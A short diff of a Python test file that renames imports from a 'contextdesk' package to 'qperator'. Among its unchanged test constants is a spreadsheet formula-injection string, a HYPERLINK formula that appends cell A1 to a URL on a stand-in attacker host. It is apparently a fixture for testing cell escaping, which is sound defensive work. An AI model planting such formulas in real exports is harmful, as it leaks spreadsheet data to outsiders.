@@ -9,9 +9,9 @@ from decimal import Decimal
 
 import pytest
 
-from contextdesk.render import build_context, render, render_all
-from contextdesk.render.basic import excel_cell
-from contextdesk.types import OutputDef
+from qperator.render import build_context, render, render_all
+from qperator.render.basic import excel_cell
+from qperator.types import OutputDef
 
 LONG_NAME = 'Acme Coatings & Sons "Benelux" Distribution N.V.'
 FORMULA = '=HYPERLINK("http://evil.example/?d="&A1,"Open")'
